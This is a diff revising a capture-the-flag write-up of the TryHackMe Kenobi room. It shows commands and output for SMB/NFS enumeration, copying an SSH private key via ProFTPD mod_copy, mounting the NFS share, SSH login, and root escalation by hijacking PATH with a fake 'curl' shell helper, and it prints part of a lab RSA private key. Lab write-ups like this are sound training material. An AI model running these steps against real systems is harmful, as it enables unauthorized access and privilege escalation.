@@ -11,13 +11,15 @@ tags:
 
 These notes are from a challenge I did @[tryhackme](https://tryhackme.com) called [Kenobi](https://tryhackme.com/room/kenobi).
 
+Addresses and transcripts are from the original room instance; use your current target address when repeating commands.
+
 ## Task 1 Scan
 
 Scan with nmap to see what (and how many) ports are open: ```nmap -sC -sV 10.10.153.226```
 
 Nmap output
 
-``` sh
+``` txt
 Starting Nmap 7.91 ( https://nmap.org ) at 2021-09-09 15:14 EDT
 Nmap scan report for 10.10.153.226
 Host is up (0.019s latency).
@@ -88,13 +90,15 @@ Service detection performed. Please report any incorrect results at https://nmap
 Nmap done: 1 IP address (1 host up) scanned in 13.19 seconds
 ```
 
+The Samba "Windows 6.1" fingerprint does not establish that this is a Windows host; the other banners and service information identify Linux services.
+
 ## Task 2 Enumerating Samba for shares
 
 Let's enumerate the SMB shares: ```nmap -p 445 --script=smb-enum-shares.nse,smb-enum-users.nse 10.10.153.226```
 
 Nmap output
 
-``` sh
+``` txt
 Starting Nmap 7.91 ( https://nmap.org ) at 2021-09-09 15:21 EDT
 Nmap scan report for 10.10.153.226
 Host is up (0.018s latency).
@@ -133,11 +137,11 @@ Host script results:
 Nmap done: 1 IP address (1 host up) scanned in 3.15 seconds
 ```
 
-Let's connect with smbclient as anonymous without a password: ```smbclient //10.10.153.226/anonymous```
+Connect explicitly with an empty username and no password: `smbclient '//10.10.153.226/anonymous' -N -U ''`.
 
 smbclient output
 
-``` sh
+``` txt
 smb: \> dir
 .                                   D        0  Wed Sep  4 06:49:09 2019
 ..                                  D        0  Wed Sep  4 06:56:07 2019
@@ -187,24 +191,26 @@ UseIPv6                         off
 # Umask 022 is a good standard umask to prevent new dirs and files
 ```
 
-You can recursively download the SMB share too. Submit the username and password as nothing.
-
-```smbget -R smb://10.10.153.226/anonymous```
-
-smbget output
+You can recursively download the share using guest access. In the [current smbget manual](https://www.samba.org/samba/docs/current/man-html/smbget.1.html), `--recursive` enables recursion and `--guest` selects guest access; `-R` means name-resolution order, not recursion.
 
 ``` sh
+smbget --recursive --guest 'smb://10.10.153.226/anonymous'
+```
+
+Historical smbget output from an older invocation (which used the local username `fab1`, not an empty username):
+
+``` txt
 Password for [fab1] connecting to //anonymous/10.10.153.226:
 Using workgroup WORKGROUP, user fab1
 smb://10.10.153.226/anonymous/log.txt
 Downloaded 11.95kB in 7 seconds
 ```
 
-In our case, port 111 is access to a network file system. Lets use nmap to enumerate this.```nmap -p 111 --script=nfs-ls,nfs-statfs,nfs-showmount 10.10.153.226```
+Port 111 is rpcbind, which lets the scripts discover NFS and mountd services. NFS itself uses port 2049 here. Enumerate the exports with `nmap -p 111 --script=nfs-ls,nfs-statfs,nfs-showmount 10.10.153.226`.
 
 nmap output
 
-``` sh
+``` txt
 Starting Nmap 7.91 ( https://nmap.org ) at 2021-09-09 15:29 EDT
 Nmap scan report for 10.10.153.226
 Host is up (0.018s latency).
@@ -217,20 +223,19 @@ PORT    STATE SERVICE
 Nmap done: 1 IP address (1 host up) scanned in 0.48 seconds
 ```
 
-## Task 3 - Gain initial access with ProFtpd
+## Task 3 - Gain initial access with ProFTPD
 
-To get the version of ProFtpd we can use netcat to connect to the machine on the FTP port:
+Connect to the FTP port with `nc 10.10.153.226 21` to read the banner:
 
-``` sh
-nc 10.10.153.226 21
+``` txt
 220 ProFTPD 1.3.5 Server (ProFTPD Default Installation) [10.10.153.226]
 ```
 
-Let us look for verunablities for this version: ```searchsploit proftpd 1.3.5```
+Look for vulnerabilities for this version: `searchsploit proftpd 1.3.5`.
 
-nmap output
+Searchsploit output:
 
-``` sh
+``` txt
 -------------------------------------------------------------------------------------------------- ---------------------------------
 Exploit Title                                                                                    |  Path
 -------------------------------------------------------------------------------------------------- ---------------------------------
@@ -243,9 +248,9 @@ Shellcodes: No Results
 Papers: No Results
 ```
 
-Let's exploit ProFtpd's [mod_copy module](http://www.proftpd.org/docs/contrib/mod_copy.html) and copy Kenobi's private key using SITE CPFR and SITE CPTO commands:
+In this vulnerable ProFTPD configuration, [mod_copy](http://www.proftpd.org/docs/contrib/mod_copy.html) accepts unauthenticated `SITE CPFR` and `SITE CPTO` commands. They copy files with the FTP service's permissions; file copying alone is not arbitrary command execution. Reconnect with Netcat and enter these FTP commands:
 
-``` sh
+``` txt
 nc 10.10.153.226 21
 220 ProFTPD 1.3.5 Server (ProFTPD Default Installation) [10.10.153.226]
 SITE CPFR /home/kenobi/.ssh/id_rsa
@@ -254,18 +259,21 @@ SITE CPTO /var/tmp/id_rsa
 250 Copy successful
 ```
 
-Lets mount the /var/tmp directory to our machine
+Mount the exported `/var` directory. The copied key at `/var/tmp/id_rsa` appears locally at `/mnt/kenobiNFS/tmp/id_rsa`; copy it to the current local directory:
 
 ``` sh
-sudo mkdir /mnt/kenobiNFS
+sudo mkdir -p /mnt/kenobiNFS
 sudo mount 10.10.153.226:/var /mnt/kenobiNFS
-ls -la /mnt/kenobiNFS
+ls -la /mnt/kenobiNFS/tmp
+cp /mnt/kenobiNFS/tmp/id_rsa ./id_rsa
+chmod 600 ./id_rsa
+sudo umount /mnt/kenobiNFS
 cat id_rsa
 ```
 
 id_rsa content
 
-``` sh
+``` txt
 -----BEGIN RSA PRIVATE KEY-----
 MIIEowIBAAKCAQEA4PeD0e0522UEj7xlrLmN68R6iSG3HMK/aTI812CTtzM9gnXs
 qpweZL+GJBB59bSG3RTPtirC3M9YNTDsuTvxw9Y/+NuUGJIq5laQZS5e2RaqI1nv
@@ -300,16 +308,21 @@ Change access rights of `id_rsa` and login as kenobi to read `user.txt`:
 ``` sh
 chmod 600 id_rsa
 ssh -i id_rsa kenobi@10.10.153.226
+```
+
+In Kenobi's remote shell:
+
+``` sh
 cat /home/kenobi/user.txt
 ```
 
 ## Task 4  Privilege Escalation with Path Variable Manipulation
 
-To search the a system for SUID bits run the following: ```find / -perm -u=s -type f 2>/dev/null```
+Search the system for SUID executables: `find / -perm -u=s -type f 2>/dev/null`.
 
 SUID bits
 
-``` sh
+``` txt
 /sbin/mount.nfs
 /usr/lib/policykit-1/polkit-agent-helper-1
 /usr/lib/dbus-1.0/dbus-daemon-launch-helper
@@ -336,7 +349,7 @@ SUID bits
 /bin/ping6
 ```
 
-Running```/usr/bin/menu``` shows us the binary is running without a full path:
+Running `/usr/bin/menu` displays these choices:
 
 ``` txt
 1. status check
@@ -344,15 +357,20 @@ Running```/usr/bin/menu``` shows us the binary is running without a full path:
 3. ifconfig
 ```
 
-We can exploit this by replacing commands e.g. sh instead of curl and then update the $PATH variable:
+Menu labels do not prove how commands are invoked. Inspect `strings /usr/bin/menu` for the unqualified `curl` command used by option 1. If it is resolved through `PATH`, place a helper named `curl` ahead of the real executable:
 
 ``` sh
 cd /tmp
-echo /bin/sh > curl
-chmod 777 curl
+printf '%s\n' '#!/bin/sh -p' 'exec /bin/sh -p' > curl
+chmod 755 curl
 export PATH=/tmp:$PATH
 echo $PATH
+```
+
+Example resulting PATH:
+
+``` txt
 /tmp:/home/kenobi/bin:/home/kenobi/.local/bin:/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin:/usr/games:/usr/local/games:/snap/bin
 ```
 
-We can now run```/usr/bin/menu``` again and when selecting #`1` we execute `sh` (instead of curl). We are now rood (run```id```) and can access the final flag: ```/cat /root/root.txt```.
+Run `/usr/bin/menu` again and select option `1`. The helper invokes a shell instead of curl; `-p` preserves an elevated effective UID if one was passed to it. Confirm the resulting identity with `id`, then read the final flag with `cat /root/root.txt`.
